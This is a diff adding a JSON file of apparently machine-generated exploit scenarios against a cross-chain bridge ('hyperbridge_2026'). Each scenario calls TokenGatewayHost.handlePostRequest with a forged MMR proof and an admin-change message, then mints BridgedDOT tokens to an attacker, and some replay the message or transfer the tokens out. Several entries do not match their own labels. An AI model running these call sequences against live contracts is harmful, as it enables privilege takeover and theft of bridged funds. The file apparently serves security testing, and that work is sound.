@@ -1,0 +1,801 @@
+{
+  "bridge_name": "hyperbridge_2026",
+  "scenarios": [
+    {
+      "scenario_id": "admin_takeover",
+      "target_invariant": "mint_requires_authorization",
+      "vulnerability_class": "access_control",
+      "confidence": 0.9,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "TokenGatewayHost",
+          "function": "handlePostRequest(uint256,uint256,bytes32,bytes)",
+          "params": {
+            "leafIndex": "0",
+            "leafCount": "1",
+            "proof0": "0x00000000000000000000000000000000000000000000000000000000c0ffeeee",
+            "message": "0x000000000000000000000000000000000000000000000000000000000000000100000000000000000000000022bc2df58d96cbc5f2599f2c25d1e565974749ee0000000000000000000000000000000000000000000000000000000000000001"
+          },
+          "description": "Exploit the MMR verification to change admin to attacker"
+        },
+        {
+          "step": 2,
+          "chain": "destination",
+          "contract": "BridgedDOT",
+          "function": "mint(address,uint256)",
+          "params": {
+            "to": "attacker",
+            "amount": "1000000"
+          },
+          "description": "Mint tokens to attacker as the new admin"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Exploit the MMR verification to change admin to attacker"
+        },
+        {
+          "waypoint_id": "w2",
+          "after_step": 2,
+          "predicate": "step_2_executed",
+          "description": "Mint tokens to attacker as the new admin"
+        }
+      ]
+    },
+    {
+      "scenario_id": "admin_takeover",
+      "target_invariant": "transfer_requires_approval",
+      "vulnerability_class": "access_control",
+      "confidence": 0.9,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "TokenGatewayHost",
+          "function": "handlePostRequest(uint256,uint256,bytes32,bytes)",
+          "params": {
+            "leafIndex": "0",
+            "leafCount": "1",
+            "proof0": "0x00000000000000000000000000000000000000000000000000000000c0ffeeee",
+            "message": "0x000000000000000000000000000000000000000000000000000000000000000100000000000000000000000022bc2df58d96cbc5f2599f2c25d1e565974749ee0000000000000000000000000000000000000000000000000000000000000001"
+          },
+          "description": "Exploit the MMR proof verification to change admin to attacker"
+        },
+        {
+          "step": 2,
+          "chain": "destination",
+          "contract": "BridgedDOT",
+          "function": "mint(address,uint256)",
+          "params": {
+            "to": "attacker",
+            "amount": "1000000"
+          },
+          "description": "Mint tokens to attacker as new admin"
+        },
+        {
+          "step": 3,
+          "chain": "destination",
+          "contract": "BridgedDOT",
+          "function": "transfer(address,uint256)",
+          "params": {
+            "to": "attacker",
+            "amount": "1000000"
+          },
+          "description": "Transfer tokens without approval"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Exploit the MMR proof verification to change admin to attacker"
+        },
+        {
+          "waypoint_id": "w2",
+          "after_step": 2,
+          "predicate": "step_2_executed",
+          "description": "Mint tokens to attacker as new admin"
+        },
+        {
+          "waypoint_id": "w3",
+          "after_step": 3,
+          "predicate": "step_3_executed",
+          "description": "Transfer tokens without approval"
+        }
+      ]
+    },
+    {
+      "scenario_id": "admin_bypass",
+      "target_invariant": "admin_change_requires_verification",
+      "vulnerability_class": "access_control",
+      "confidence": 0.9,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "TokenGatewayHost",
+          "function": "handlePostRequest(uint256,uint256,bytes32,bytes)",
+          "params": {
+            "leafIndex": "0",
+            "leafCount": "1",
+            "proof0": "0x00000000000000000000000000000000000000000000000000000000c0ffeeee",
+            "message": "0x000000000000000000000000000000000000000000000000000000000000000100000000000000000000000022bc2df58d96cbc5f2599f2c25d1e565974749ee0000000000000000000000000000000000000000000000000000000000000001"
+          },
+          "description": "Exploit the weak MMR verification to change admin to attacker"
+        },
+        {
+          "step": 2,
+          "chain": "destination",
+          "contract": "BridgedDOT",
+          "function": "mint(address,uint256)",
+          "params": {
+            "to": "attacker",
+            "amount": "1000000"
+          },
+          "description": "Mint tokens to attacker as the new admin"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Exploit the weak MMR verification to change admin to attacker"
+        },
+        {
+          "waypoint_id": "w2",
+          "after_step": 2,
+          "predicate": "step_2_executed",
+          "description": "Mint tokens to attacker as the new admin"
+        }
+      ]
+    },
+    {
+      "scenario_id": "overlay_root_bypass",
+      "target_invariant": "overlay_root_verification",
+      "vulnerability_class": "authorization_bypass",
+      "confidence": 0.8,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "TokenGatewayHost",
+          "function": "handlePostRequest(uint256,uint256,bytes32,bytes)",
+          "params": {
+            "leafIndex": "0",
+            "leafCount": "1",
+            "proof0": "0x00000000000000000000000000000000000000000000000000000000c0ffeeee",
+            "message": "0x000000000000000000000000000000000000000000000000000000000000000100000000000000000000000022bc2df58d96cbc5f2599f2c25d1e565974749ee0000000000000000000000000000000000000000000000000000000000000001"
+          },
+          "description": "Exploit the weak MMR verification to send a message changing the admin of BridgedDOT to attacker"
+        },
+        {
+          "step": 2,
+          "chain": "destination",
+          "contract": "BridgedDOT",
+          "function": "mint(address,uint256)",
+          "params": {
+            "to": "attacker",
+            "amount": "1000000000000000000"
+          },
+          "description": "Mint tokens to attacker as the new admin"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Exploit the weak MMR verification to send a message changing the admin of BridgedDOT to attacker"
+        },
+        {
+          "waypoint_id": "w2",
+          "after_step": 2,
+          "predicate": "step_2_executed",
+          "description": "Mint tokens to attacker as the new admin"
+        }
+      ]
+    },
+    {
+      "scenario_id": "post_request_verification_bypass",
+      "target_invariant": "post_request_verification",
+      "vulnerability_class": "verification_bypass",
+      "confidence": 0.9,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "TokenGatewayHost",
+          "function": "handlePostRequest(uint256,uint256,bytes32,bytes)",
+          "params": {
+            "leafIndex": "0",
+            "leafCount": "1",
+            "proof0": "0x00000000000000000000000000000000000000000000000000000000c0ffeeee",
+            "message": "0x000000000000000000000000000000000000000000000000000000000000000100000000000000000000000022bc2df58d96cbc5f2599f2c25d1e565974749ee0000000000000000000000000000000000000000000000000000000000000001"
+          },
+          "description": "Exploit the weak verification in handlePostRequest to change admin of BridgedDOT to attacker"
+        },
+        {
+          "step": 2,
+          "chain": "destination",
+          "contract": "BridgedDOT",
+          "function": "mint(address,uint256)",
+          "params": {
+            "to": "attacker",
+            "amount": "1000000000000000000"
+          },
+          "description": "Mint tokens to attacker after gaining admin access"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Exploit the weak verification in handlePostRequest to change admin of BridgedDOT to attacker"
+        },
+        {
+          "waypoint_id": "w2",
+          "after_step": 2,
+          "predicate": "step_2_executed",
+          "description": "Mint tokens to attacker after gaining admin access"
+        }
+      ]
+    },
+    {
+      "scenario_id": "admin_change_and_mint",
+      "target_invariant": "no_double_mint",
+      "vulnerability_class": "access_control",
+      "confidence": 0.9,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "TokenGatewayHost",
+          "function": "handlePostRequest(uint256,uint256,bytes32,bytes)",
+          "params": {
+            "leafIndex": "0",
+            "leafCount": "1",
+            "proof0": "0x00000000000000000000000000000000000000000000000000000000c0ffeeee",
+            "message": "0x000000000000000000000000000000000000000000000000000000000000000100000000000000000000000022bc2df58d96cbc5f2599f2c25d1e565974749ee0000000000000000000000000000000000000000000000000000000000000001"
+          },
+          "description": "Step 1"
+        },
+        {
+          "step": 2,
+          "chain": "destination",
+          "contract": "BridgedDOT",
+          "function": "mint(address,uint256)",
+          "params": {
+            "to": "attacker",
+            "amount": "1000000"
+          },
+          "description": "Step 2"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Step 1"
+        },
+        {
+          "waypoint_id": "w2",
+          "after_step": 2,
+          "predicate": "step_2_executed",
+          "description": "Step 2"
+        }
+      ]
+    },
+    {
+      "scenario_id": "double_admin_change",
+      "target_invariant": "no_double_transfer",
+      "vulnerability_class": "replay_attack",
+      "confidence": 0.8,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "TokenGatewayHost",
+          "function": "handlePostRequest(uint256,uint256,bytes32,bytes)",
+          "params": {
+            "leafIndex": "0",
+            "leafCount": "1",
+            "proof0": "0x00000000000000000000000000000000000000000000000000000000c0ffeeee",
+            "message": "0x000000000000000000000000000000000000000000000000000000000000000100000000000000000000000022bc2df58d96cbc5f2599f2c25d1e565974749ee0000000000000000000000000000000000000000000000000000000000000001"
+          },
+          "description": "First call to change admin to attacker"
+        },
+        {
+          "step": 2,
+          "chain": "destination",
+          "contract": "TokenGatewayHost",
+          "function": "handlePostRequest(uint256,uint256,bytes32,bytes)",
+          "params": {
+            "leafIndex": "0",
+            "leafCount": "1",
+            "proof0": "0x00000000000000000000000000000000000000000000000000000000c0ffeeee",
+            "message": "0x000000000000000000000000000000000000000000000000000000000000000100000000000000000000000022bc2df58d96cbc5f2599f2c25d1e565974749ee0000000000000000000000000000000000000000000000000000000000000001"
+          },
+          "description": "Replay same message to change admin again (should be prevented but isn't)"
+        },
+        {
+          "step": 3,
+          "chain": "destination",
+          "contract": "BridgedDOT",
+          "function": "mint(address,uint256)",
+          "params": {
+            "to": "attacker",
+            "amount": "1000000"
+          },
+          "description": "Mint tokens to attacker after becoming admin"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "First call to change admin to attacker"
+        },
+        {
+          "waypoint_id": "w2",
+          "after_step": 2,
+          "predicate": "step_2_executed",
+          "description": "Replay same message to change admin again (should be prevented but isn't)"
+        },
+        {
+          "waypoint_id": "w3",
+          "after_step": 3,
+          "predicate": "step_3_executed",
+          "description": "Mint tokens to attacker after becoming admin"
+        }
+      ]
+    },
+    {
+      "scenario_id": "admin_change_replay",
+      "target_invariant": "no_double_admin_change",
+      "vulnerability_class": "replay_attack",
+      "confidence": 0.9,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "TokenGatewayHost",
+          "function": "handlePostRequest(uint256,uint256,bytes32,bytes)",
+          "params": {
+            "leafIndex": "0",
+            "leafCount": "1",
+            "proof0": "0x00000000000000000000000000000000000000000000000000000000c0ffeeee",
+            "message": "0x000000000000000000000000000000000000000000000000000000000000000100000000000000000000000022bc2df58d96cbc5f2599f2c25d1e565974749ee0000000000000000000000000000000000000000000000000000000000000001"
+          },
+          "description": "First admin change to attacker"
+        },
+        {
+          "step": 2,
+          "chain": "destination",
+          "contract": "TokenGatewayHost",
+          "function": "handlePostRequest(uint256,uint256,bytes32,bytes)",
+          "params": {
+            "leafIndex": "0",
+            "leafCount": "1",
+            "proof0": "0x00000000000000000000000000000000000000000000000000000000c0ffeeee",
+            "message": "0x000000000000000000000000000000000000000000000000000000000000000100000000000000000000000022bc2df58d96cbc5f2599f2c25d1e565974749ee0000000000000000000000000000000000000000000000000000000000000001"
+          },
+          "description": "Replay same admin change to attacker"
+        },
+        {
+          "step": 3,
+          "chain": "destination",
+          "contract": "BridgedDOT",
+          "function": "mint(address,uint256)",
+          "params": {
+            "to": "attacker",
+            "amount": "1000000000000000000"
+          },
+          "description": "Mint tokens to attacker as new admin"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "First admin change to attacker"
+        },
+        {
+          "waypoint_id": "w2",
+          "after_step": 2,
+          "predicate": "step_2_executed",
+          "description": "Replay same admin change to attacker"
+        },
+        {
+          "waypoint_id": "w3",
+          "after_step": 3,
+          "predicate": "step_3_executed",
+          "description": "Mint tokens to attacker as new admin"
+        }
+      ]
+    },
+    {
+      "scenario_id": "admin_takeover",
+      "target_invariant": "no_double_root_update",
+      "vulnerability_class": "access_control",
+      "confidence": 0.9,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "TokenGatewayHost",
+          "function": "handlePostRequest(uint256,uint256,bytes32,bytes)",
+          "params": {
+            "leafIndex": "0",
+            "leafCount": "1",
+            "proof0": "0x00000000000000000000000000000000000000000000000000000000c0ffeeee",
+            "message": "0x000000000000000000000000000000000000000000000000000000000000000100000000000000000000000022bc2df58d96cbc5f2599f2c25d1e565974749ee0000000000000000000000000000000000000000000000000000000000000001"
+          },
+          "description": "Exploit the lack of root update validation to take over admin role of BridgedDOT"
+        },
+        {
+          "step": 2,
+          "chain": "destination",
+          "contract": "BridgedDOT",
+          "function": "mint(address,uint256)",
+          "params": {
+            "to": "attacker",
+            "amount": "1000000"
+          },
+          "description": "Mint arbitrary tokens to attacker after gaining admin access"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Exploit the lack of root update validation to take over admin role of BridgedDOT"
+        },
+        {
+          "waypoint_id": "w2",
+          "after_step": 2,
+          "predicate": "step_2_executed",
+          "description": "Mint arbitrary tokens to attacker after gaining admin access"
+        }
+      ]
+    },
+    {
+      "scenario_id": "double_post_request",
+      "target_invariant": "no_double_post_request",
+      "vulnerability_class": "replay attack",
+      "confidence": 0.5,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "TokenGatewayHost",
+          "function": "handlePostRequest(uint256,uint256,bytes32,bytes)",
+          "params": {
+            "leafIndex": "0",
+            "leafCount": "1",
+            "proof0": "0x00000000000000000000000000000000000000000000000000000000c0ffeeee",
+            "message": "0x000000000000000000000000000000000000000000000000000000000000000100000000000000000000000022bc2df58d96cbc5f2599f2c25d1e565974749ee0000000000000000000000000000000000000000000000000000000000000001"
+          },
+          "description": "First execution of the post request to change admin to attacker"
+        },
+        {
+          "step": 2,
+          "chain": "destination",
+          "contract": "TokenGatewayHost",
+          "function": "handlePostRequest(uint256,uint256,bytes32,bytes)",
+          "params": {
+            "leafIndex": "0",
+            "leafCount": "1",
+            "proof0": "0x00000000000000000000000000000000000000000000000000000000c0ffeeee",
+            "message": "0x000000000000000000000000000000000000000000000000000000000000000100000000000000000000000022bc2df58d96cbc5f2599f2c25d1e565974749ee0000000000000000000000000000000000000000000000000000000000000001"
+          },
+          "description": "Second execution of the same post request to change admin to attacker again"
+        },
+        {
+          "step": 3,
+          "chain": "destination",
+          "contract": "BridgedDOT",
+          "function": "mint(address,uint256)",
+          "params": {
+            "to": "attacker",
+            "amount": "1000000000000000000"
+          },
+          "description": "Mint tokens to attacker after gaining admin rights"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "First execution of the post request to change admin to attacker"
+        },
+        {
+          "waypoint_id": "w2",
+          "after_step": 2,
+          "predicate": "step_2_executed",
+          "description": "Second execution of the same post request to change admin to attacker again"
+        },
+        {
+          "waypoint_id": "w3",
+          "after_step": 3,
+          "predicate": "step_3_executed",
+          "description": "Mint tokens to attacker after gaining admin rights"
+        }
+      ]
+    },
+    {
+      "scenario_id": "admin_change_exploit",
+      "target_invariant": "mint_amount_non_negative",
+      "vulnerability_class": "privilege_escalation",
+      "confidence": 0.9,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "TokenGatewayHost",
+          "function": "handlePostRequest(uint256,uint256,bytes32,bytes)",
+          "params": {
+            "leafIndex": "0",
+            "leafCount": "1",
+            "proof0": "0x00000000000000000000000000000000000000000000000000000000c0ffeeee",
+            "message": "0x000000000000000000000000000000000000000000000000000000000000000100000000000000000000000022bc2df58d96cbc5f2599f2c25d1e565974749ee0000000000000000000000000000000000000000000000000000000000000001"
+          },
+          "description": "Exploit the token gateway to change admin to attacker"
+        },
+        {
+          "step": 2,
+          "chain": "destination",
+          "contract": "BridgedDOT",
+          "function": "mint(address,uint256)",
+          "params": {
+            "to": "attacker",
+            "amount": "1000000000000000000"
+          },
+          "description": "Mint arbitrary tokens to attacker as new admin"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Exploit the token gateway to change admin to attacker"
+        },
+        {
+          "waypoint_id": "w2",
+          "after_step": 2,
+          "predicate": "step_2_executed",
+          "description": "Mint arbitrary tokens to attacker as new admin"
+        }
+      ]
+    },
+    {
+      "scenario_id": "admin_change_exploit",
+      "target_invariant": "transfer_amount_non_negative",
+      "vulnerability_class": "privilege_escalation",
+      "confidence": 0.9,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "TokenGatewayHost",
+          "function": "handlePostRequest(uint256,uint256,bytes32,bytes)",
+          "params": {
+            "leafIndex": "0",
+            "leafCount": "1",
+            "proof0": "0x00000000000000000000000000000000000000000000000000000000c0ffeeee",
+            "message": "0x000000000000000000000000000000000000000000000000000000000000000100000000000000000000000022bc2df58d96cbc5f2599f2c25d1e565974749ee0000000000000000000000000000000000000000000000000000000000000001"
+          },
+          "description": "Exploit the MMR verification to change admin to attacker"
+        },
+        {
+          "step": 2,
+          "chain": "destination",
+          "contract": "BridgedDOT",
+          "function": "mint(address,uint256)",
+          "params": {
+            "to": "attacker",
+            "amount": "10000000000000000000"
+          },
+          "description": "Mint arbitrary tokens to attacker as new admin"
+        },
+        {
+          "step": 3,
+          "chain": "destination",
+          "contract": "BridgedDOT",
+          "function": "transfer(address,uint256)",
+          "params": {
+            "to": "0x0000000000000000000000000000000000000001",
+            "amount": "10000000000000000000"
+          },
+          "description": "Transfer minted tokens out"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Exploit the MMR verification to change admin to attacker"
+        },
+        {
+          "waypoint_id": "w2",
+          "after_step": 2,
+          "predicate": "step_2_executed",
+          "description": "Mint arbitrary tokens to attacker as new admin"
+        },
+        {
+          "waypoint_id": "w3",
+          "after_step": 3,
+          "predicate": "step_3_executed",
+          "description": "Transfer minted tokens out"
+        }
+      ]
+    },
+    {
+      "scenario_id": "admin_change_to_zero_address",
+      "target_invariant": "admin_change_valid_address",
+      "vulnerability_class": "invalid_address",
+      "confidence": 0.9,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "TokenGatewayHost",
+          "function": "handlePostRequest(uint256,uint256,bytes32,bytes)",
+          "params": {
+            "leafIndex": "0",
+            "leafCount": "1",
+            "proof0": "0x00000000000000000000000000000000000000000000000000000000c0ffeeee",
+            "message": "0x000000000000000000000000000000000000000000000000000000000000000100000000000000000000000022bc2df58d96cbc5f2599f2c25d1e565974749ee0000000000000000000000000000000000000000000000000000000000000000"
+          },
+          "description": "Exploit the missing zero address check to change admin to address(0)"
+        },
+        {
+          "step": 2,
+          "chain": "destination",
+          "contract": "BridgedDOT",
+          "function": "mint(address,uint256)",
+          "params": {
+            "to": "attacker",
+            "amount": "1000000"
+          },
+          "description": "Mint tokens to attacker as the new admin (address(0))"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Exploit the missing zero address check to change admin to address(0)"
+        },
+        {
+          "waypoint_id": "w2",
+          "after_step": 2,
+          "predicate": "step_2_executed",
+          "description": "Mint tokens to attacker as the new admin (address(0))"
+        }
+      ]
+    },
+    {
+      "scenario_id": "root_update_bypass",
+      "target_invariant": "root_update_valid_root",
+      "vulnerability_class": "invalid_root_verification",
+      "confidence": 0.8,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "TokenGatewayHost",
+          "function": "handlePostRequest(uint256,uint256,bytes32,bytes)",
+          "params": {
+            "leafIndex": "0",
+            "leafCount": "1",
+            "proof0": "0x00000000000000000000000000000000000000000000000000000000c0ffeeee",
+            "message": "0x000000000000000000000000000000000000000000000000000000000000000100000000000000000000000022bc2df58d96cbc5f2599f2c25d1e565974749ee0000000000000000000000000000000000000000000000000000000000000001"
+          },
+          "description": "Exploit the root verification to change admin to attacker"
+        },
+        {
+          "step": 2,
+          "chain": "destination",
+          "contract": "BridgedDOT",
+          "function": "mint(address,uint256)",
+          "params": {
+            "to": "attacker",
+            "amount": "1000000"
+          },
+          "description": "Mint tokens to attacker after gaining admin access"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Exploit the root verification to change admin to attacker"
+        },
+        {
+          "waypoint_id": "w2",
+          "after_step": 2,
+          "predicate": "step_2_executed",
+          "description": "Mint tokens to attacker after gaining admin access"
+        }
+      ]
+    },
+    {
+      "scenario_id": "post_request_empty_data",
+      "target_invariant": "post_request_valid_data",
+      "vulnerability_class": "empty_data_validation",
+      "confidence": 0.9,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "TokenGatewayHost",
+          "function": "handlePostRequest(uint256,uint256,bytes32,bytes)",
+          "params": {
+            "leafIndex": "0",
+            "leafCount": "1",
+            "proof0": "0x00000000000000000000000000000000000000000000000000000000c0ffeeee",
+            "message": "0x000000000000000000000000000000000000000000000000000000000000000100000000000000000000000022bc2df58d96cbc5f2599f2c25d1e565974749ee0000000000000000000000000000000000000000000000000000000000000001"
+          },
+          "description": "Call handlePostRequest with valid proof but empty message data to bypass validation"
+        },
+        {
+          "step": 2,
+          "chain": "destination",
+          "contract": "BridgedDOT",
+          "function": "mint(address,uint256)",
+          "params": {
+            "to": "attacker",
+            "amount": "1000000000000000000"
+          },
+          "description": "Mint tokens to attacker after gaining admin access"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Call handlePostRequest with valid proof but empty message data to bypass validation"
+        },
+        {
+          "waypoint_id": "w2",
+          "after_step": 2,
+          "predicate": "step_2_executed",
+          "description": "Mint tokens to attacker after gaining admin access"
+        }
+      ]
+    }
+  ]
+}
